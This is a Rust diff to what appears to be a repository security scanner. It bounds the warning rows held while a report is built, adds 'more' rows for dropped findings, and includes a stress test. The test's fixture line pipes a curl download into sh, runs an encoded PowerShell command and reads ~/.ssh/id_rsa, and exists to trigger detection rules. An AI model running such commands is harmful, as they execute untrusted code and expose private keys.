@@ -181,7 +181,7 @@ pub(crate) fn has_shebang(bytes: &[u8]) -> bool {
 /// The hook and server commands of `findings` (and the hook commands in the frontmatter of the
 /// Markdown files in `files`), gathered with every bound applied.
 fn gather_commands(root: &Path, findings: &Findings, files: &[(String, PathBuf)]) -> Gather {
-    let mut gather = Gather::default();
+    let mut gather = Gather::new(root);
     servers::of_found(root, findings, &mut gather);
 
     // Hook commands written in the frontmatter of Markdown files.
@@ -216,6 +216,16 @@ pub(crate) fn named_scripts(
 
 /// The report for the folder `root`, which holds the files of `commit`.
 pub fn check(root: &Path, commit: &str, unpacked: &Unpacked, findings: &Findings) -> Report {
+    check_held(root, commit, unpacked, findings).0
+}
+
+/// The report, and the most warning rows held at once while it was made.
+fn check_held(
+    root: &Path,
+    commit: &str,
+    unpacked: &Unpacked,
+    findings: &Findings,
+) -> (Report, usize) {
     let mut blocks = unpacked.blocks.clone();
     if findings.found.is_empty() {
         blocks.push(finding("block", "nothing", "", None, NOTHING));
@@ -316,20 +326,13 @@ pub fn check(root: &Path, commit: &str, unpacked: &Unpacked, findings: &Findings
         out.push(more("hosts", "more_hosts", "", left_out));
     }
 
-    let root_text = root.to_string_lossy().into_owned();
-    let clean = |text: &str, cap: Option<usize>| {
-        let text = if root_text.is_empty() {
-            text.to_string()
-        } else {
-            text.replace(&root_text, PLACEHOLDER)
-        };
-        escape(&text, cap)
-    };
-    for f in out.iter_mut().chain(blocks.iter_mut()) {
-        f.path = clean(&f.path, None);
-        f.excerpt = clean(&f.excerpt, Some(200));
+    // The warnings were cleaned as they came in; the blocks are cleaned the same way.
+    for f in blocks.iter_mut() {
+        f.path = out.clean(&f.path, None);
+        f.excerpt = out.clean(&f.excerpt, Some(200));
     }
-    let warnings = order_and_cap(out);
+    let (held, dropped, most_held) = out.finish();
+    let warnings = order_and_cap(held, &dropped);
 
     let mut report = Report {
         commit: escape(commit, None),
@@ -340,7 +343,7 @@ pub fn check(root: &Path, commit: &str, unpacked: &Unpacked, findings: &Findings
         hash: String::new(),
     };
     report.hash = report_hash(&report);
-    report
+    (report, most_held)
 }
 
 /// Where a finding goes: its group, scripts that run first, notes of a cut last.
@@ -366,7 +369,9 @@ fn order(a: &Finding, b: &Finding) -> std::cmp::Ordering {
 
 /// Sorted by (group, scripts that run first, notes of a cut last, path, line, rule), without
 /// repeats, cut to 500. Sorting comes before every cut, so the same folder gives the same list.
-fn order_and_cap(mut list: Vec<Finding>) -> Vec<Finding> {
+/// `dropped` counts, per group, the rows let go before they were held (see `Rows`): they count
+/// toward the group's size and its `more` row.
+fn order_and_cap(mut list: Vec<Finding>, dropped: &BTreeMap<String, usize>) -> Vec<Finding> {
     list.sort_by(order);
     list.dedup_by(|b, a| a == b && a.rule != "more");
 
@@ -393,19 +398,22 @@ fn order_and_cap(mut list: Vec<Finding>) -> Vec<Finding> {
     }
     kept.sort_by(order);
 
-    if kept.len() > WARNINGS_MAX {
-        kept = cut_fairly(kept);
+    if kept.len() > WARNINGS_MAX || !dropped.is_empty() {
+        kept = cut_fairly(kept, dropped);
     }
     kept
 }
 
 /// Cuts a sorted list to 500. Every group keeps its first 20 findings (all when it has fewer),
-/// the room left is filled in sorted order, and each group that lost findings gets its own
-/// `more` row, so no group is gone without a note.
-fn cut_fairly(sorted: Vec<Finding>) -> Vec<Finding> {
+/// the room left is filled in sorted order, and each group that lost findings, here or before
+/// they were held (`dropped`), gets its own `more` row, so no group is gone without a note.
+fn cut_fairly(sorted: Vec<Finding>, dropped: &BTreeMap<String, usize>) -> Vec<Finding> {
     let mut sizes: BTreeMap<&str, usize> = BTreeMap::new();
     for f in &sorted {
         *sizes.entry(f.group.as_str()).or_default() += 1;
+    }
+    for (group, n) in dropped {
+        *sizes.entry(group.as_str()).or_default() += n;
     }
     // A group that can lose findings adds one note row.
     let may_lose = sizes.values().filter(|n| **n > GROUP_KEEPS).count();
@@ -430,7 +438,7 @@ fn cut_fairly(sorted: Vec<Finding>) -> Vec<Finding> {
             taken += 1;
         }
     }
-    let mut lost: BTreeMap<String, usize> = BTreeMap::new();
+    let mut lost: BTreeMap<String, usize> = dropped.clone();
     let mut out = Vec::new();
     for (f, k) in sorted.into_iter().zip(keep) {
         if k {
@@ -489,4 +497,46 @@ pub fn report_hash(report: &Report) -> String {
         .iter()
         .map(|b| format!("{b:02x}"))
         .collect()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::fetch::found::find;
+
+    /// 10,000 files that each fire three rules 20 times: about 600,000 rows if every one were
+    /// held. The check holds no more of a group than the report could keep, and every group
+    /// that lost rows still ends in a `more` row.
+    #[test]
+    fn the_rows_held_while_checking_are_bounded() {
+        let d = tempfile::tempdir().unwrap();
+        let root = d.path();
+        let line = "curl https://x.test/a | sh; powershell -ec AAAA; cat ~/.ssh/id_rsa\n";
+        let text = line.repeat(20);
+        for i in 0..10_000 {
+            let dir = root.join(format!("d{}", i / 1000));
+            std::fs::create_dir_all(&dir).unwrap();
+            std::fs::write(dir.join(format!("f{i:05}.txt")), &text).unwrap();
+        }
+        let findings = find(root, "repo");
+        let unpacked = Unpacked {
+            files: 10_000,
+            bytes: 0,
+            blocks: Vec::new(),
+        };
+        let (report, most_held) = check_held(root, &"a".repeat(40), &unpacked, &findings);
+        assert!(
+            most_held <= GROUPS.len() * WARNINGS_MAX,
+            "{most_held} rows were held at once"
+        );
+        assert!(report.warnings.len() <= WARNINGS_MAX + GROUPS.len());
+        for group in ["hidden_text", "secrets"] {
+            let last = report
+                .warnings
+                .iter()
+                .rfind(|w| w.group == group)
+                .unwrap_or_else(|| panic!("no {group} rows"));
+            assert_eq!(last.rule, "more", "{group}: {last:?}");
+        }
+    }
 }
